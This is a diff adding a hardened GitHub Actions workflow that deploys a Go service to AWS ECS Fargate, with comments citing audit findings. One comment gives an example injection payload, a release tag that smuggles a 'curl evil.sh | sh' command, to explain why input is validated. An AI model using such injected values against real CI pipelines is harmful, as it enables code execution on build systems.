@@ -1,0 +1,236 @@
+name: "Deploy Production (ECS Fargate)"
+
+on:
+  release:
+    types: [ published ]
+  workflow_dispatch:
+    inputs:
+      confirm:
+        description: 'Type DEPLOY (exactly) to confirm a production release'
+        required: true
+        # No default. The previous default was the literal string "DEPLOY", which
+        # satisfied the confirmation step without anyone typing anything, so the
+        # gate could never refuse a manual production deploy (F-74).
+        type: string
+
+permissions:
+  id-token: write
+  contents: read
+
+env:
+  AWS_REGION: ap-south-1
+  ENVIRONMENT: production
+  ECS_CLUSTER: scandrix-production-cluster
+
+jobs:
+  verify:
+    name: "Validate Release Guardrails"
+    runs-on: ubuntu-latest
+    steps:
+      - name: Verify Confirmation
+        if: github.event_name == 'workflow_dispatch'
+        env:
+          CONFIRM_INPUT: ${{ github.event.inputs.confirm }}
+        run: |
+          # Compare against an explicit, operator-typed value. Quoted so the
+          # value is treated as a string and never word-split.
+          if [ "$CONFIRM_INPUT" != "DEPLOY" ] || [ -z "$CONFIRM_INPUT" ]; then
+            echo "Deployment cancelled: Confirmation did not match DEPLOY"
+            exit 1
+          fi
+
+      - name: Checkout Code for Release Hygiene Check
+        uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262 # v4
+
+      - name: Verify No Tracked Keys/Envs and Dockerignore Coverage
+        run: |
+          set -euo pipefail
+          tracked=$(git ls-files '*.pem' '*.key' '.env*' | grep -v -E '^\.env\.(example|production\.template|sample)$' || true)
+          if [ -n "$tracked" ]; then
+            echo "::error::Refusing production deploy with tracked credential files:"
+            echo "$tracked"
+            exit 1
+          fi
+          test -f .dockerignore
+          grep -Fqx '**/.env' .dockerignore
+          grep -Fqx '**/.env.*' .dockerignore
+          grep -Fqx '**/*.pem' .dockerignore
+          grep -Fqx '**/*.key' .dockerignore
+
+      - name: Set up Go
+        uses: actions/setup-go@40f1582b2485089dde7abd97c1529aa768e1baff # v5
+        with:
+          go-version-file: "go.mod"
+          cache: true
+
+      - name: Verify Env Contract, OpenAPI Parity & Canary CLI
+        run: |
+          go test -race ./cmd/envcheck/...
+          go test -race ./internal/api -run TestOpenAPISpecValidRefsNoEmptyKeysAndRouterParity
+          go test -race ./cmd/canary/...
+          go build ./cmd/canary ./cmd/api ./cmd/worker ./cmd/webhooks
+
+  migrate:
+    name: "Run Pre-Deploy Production DB Migrations"
+    needs: verify
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+    steps:
+      - name: Checkout Code
+        uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262 # v4
+
+      - name: Set up Go
+        uses: actions/setup-go@40f1582b2485089dde7abd97c1529aa768e1baff # v5
+        with:
+          go-version-file: 'go.mod'
+
+      - name: Apply Production Database Migrations
+        env:
+          MIGRATION_DATABASE_URL: ${{ secrets.MIGRATION_DATABASE_URL }}
+          DIRECT_URL: ${{ secrets.DIRECT_URL }}
+          DATABASE_URL_UNPOOLED: ${{ secrets.DATABASE_URL_UNPOOLED }}
+          DATABASE_URL: ${{ secrets.DATABASE_URL }}
+        run: |
+          if [ -z "${MIGRATION_DATABASE_URL}${DIRECT_URL}${DATABASE_URL_UNPOOLED}${DATABASE_URL}" ]; then
+            echo "::error::Missing production migration database URL secret (MIGRATION_DATABASE_URL, DIRECT_URL, DATABASE_URL_UNPOOLED, or DATABASE_URL)."
+            exit 1
+          fi
+          go run ./cmd/migrate ./migrations
+
+  deploy-production:
+    name: "Deploy Production Services"
+    needs: migrate
+    runs-on: ubuntu-latest
+    environment: production
+    strategy:
+      fail-fast: false
+      matrix:
+        service:
+          - name: "api"
+            dockerfile: "docker/api.Dockerfile"
+            ecs_service: "scandrix-production-api"
+          - name: "worker"
+            dockerfile: "docker/worker.Dockerfile"
+            ecs_service: "scandrix-production-worker"
+          - name: "webhooks"
+            dockerfile: "docker/webhooks.Dockerfile"
+            ecs_service: "scandrix-production-webhooks"
+
+    steps:
+      - name: Checkout Code
+        uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262 # v4
+
+      - name: Configure AWS Credentials (OIDC)
+        uses: aws-actions/configure-aws-credentials@ff717079ee2060e4bcee96c4779b553acc87447c # v4
+        with:
+          role-to-assume: ${{ secrets.AWS_PROD_DEPLOY_ROLE_ARN }}
+          aws-region: ${{ env.AWS_REGION }}
+
+      - name: Log in to Amazon ECR
+        id: login-ecr
+        uses: aws-actions/amazon-ecr-login@7290e214a610b32bc0eef81748948b6d466a8783 # v2
+
+      - name: Determine Image Tags
+        id: tags
+        # Event data is passed through env, never interpolated into the script
+        # body. `${{ }}` inside run: is substituted before the shell sees it, so
+        # a tag named `v1"; curl evil.sh | sh; #` would execute. It is also
+        # the immutable image tag, so it is validated rather than trusted.
+        # AUDIT_REMEDIATION.md F-69.
+        env:
+          EVENT_NAME: ${{ github.event_name }}
+          RELEASE_TAG: ${{ github.event.release.tag_name }}
+        run: |
+          set -euo pipefail
+          SHA_SHORT=$(git rev-parse --short HEAD)
+          echo "tag_sha=${SHA_SHORT}" >> "$GITHUB_OUTPUT"
+          if [ "$EVENT_NAME" = "release" ]; then
+            # Conservative charset: alphanumerics, dot, dash, underscore.
+            # `case` is used rather than `grep -E`, which is line-oriented and
+            # would accept a value whose first line matches while later lines
+            # inject extra $GITHUB_OUTPUT entries.
+            case "$RELEASE_TAG" in
+              ""|*[!A-Za-z0-9._-]*)
+                echo "::error::release tag failed validation, refusing to build"
+                exit 1
+                ;;
+            esac
+            if [ "${#RELEASE_TAG}" -gt 128 ]; then
+              echo "::error::release tag too long, refusing to build"
+              exit 1
+            fi
+            echo "tag_version=${RELEASE_TAG}" >> "$GITHUB_OUTPUT"
+          else
+            echo "tag_version=manual-${SHA_SHORT}" >> "$GITHUB_OUTPUT"
+          fi
+
+      - name: Set up Docker Buildx
+        uses: docker/setup-buildx-action@8d2750c68a42422c14e847fe6c8ac0403b4cbd6f # v3
+
+      - name: Build and Push Docker Image to ECR
+        uses: docker/build-push-action@ca052bb54ab0790a636c9b5f226502c73d547a25 # v5
+        with:
+          context: .
+          file: ${{ matrix.service.dockerfile }}
+          push: true
+          tags: |
+            ${{ steps.login-ecr.outputs.registry }}/scandrix-${{ matrix.service.name }}:${{ steps.tags.outputs.tag_version }}
+            ${{ steps.login-ecr.outputs.registry }}/scandrix-${{ matrix.service.name }}:${{ steps.tags.outputs.tag_sha }}
+            # No :latest in production. Every tag pushed here is immutable
+            # (release version or commit sha), so a deployment can be traced to
+            # exactly what it runs and cannot be silently repointed by a later
+            # push (AUDIT_REMEDIATION.md F-61).
+          cache-from: type=gha
+          cache-to: type=gha,mode=max
+
+      - name: Register New Task Definition Revision
+        id: task-def
+        env:
+          SERVICE_NAME: ${{ matrix.service.name }}
+          IMAGE_URI: ${{ steps.login-ecr.outputs.registry }}/scandrix-${{ matrix.service.name }}:${{ steps.tags.outputs.tag_sha }}
+          ECS_SERVICE: ${{ matrix.service.ecs_service }}
+        run: |
+          set -euo pipefail
+          TASK_DEF_JSON=$(aws ecs describe-task-definition \
+            --task-definition "${ECS_SERVICE}" \
+            --region "${AWS_REGION}" \
+            --query 'taskDefinition' \
+            --output json)
+
+          NEW_CONTAINER_DEFS=$(echo "$TASK_DEF_JSON" | jq \
+            --arg IMAGE "$IMAGE_URI" \
+            --arg CONTAINER "$SERVICE_NAME" \
+            '.containerDefinitions | map(if .name == $CONTAINER then .image = $IMAGE else . end)')
+
+          NEW_TASK_DEF_ARN=$(aws ecs register-task-definition \
+            --family "$(echo "$TASK_DEF_JSON" | jq -r '.family')" \
+            --task-role-arn "$(echo "$TASK_DEF_JSON" | jq -r '.taskRoleArn // empty')" \
+            --execution-role-arn "$(echo "$TASK_DEF_JSON" | jq -r '.executionRoleArn // empty')" \
+            --network-mode "$(echo "$TASK_DEF_JSON" | jq -r '.networkMode // empty')" \
+            --cpu "$(echo "$TASK_DEF_JSON" | jq -r '.cpu // empty')" \
+            --memory "$(echo "$TASK_DEF_JSON" | jq -r '.memory // empty')" \
+            --requires-compatibilities "$(echo "$TASK_DEF_JSON" | jq -r '.requiresCompatibilities // empty | join(" ")')" \
+            --container-definitions "$NEW_CONTAINER_DEFS" \
+            --region "${AWS_REGION}" \
+            --query 'taskDefinition.taskDefinitionArn' \
+            --output text)
+
+          echo "task_def_arn=${NEW_TASK_DEF_ARN}" >> "$GITHUB_OUTPUT"
+
+      - name: Trigger Rolling ECS Deployment
+        run: |
+          aws ecs update-service \
+            --cluster ${{ env.ECS_CLUSTER }} \
+            --service ${{ matrix.service.ecs_service }} \
+            --task-definition ${{ steps.task-def.outputs.task_def_arn }} \
+            --force-new-deployment \
+            --region ${{ env.AWS_REGION }}
+
+      - name: Wait for ECS Service Stability
+        run: |
+          aws ecs wait services-stable \
+            --cluster ${{ env.ECS_CLUSTER }} \
+            --services ${{ matrix.service.ecs_service }} \
+            --region ${{ env.AWS_REGION }}
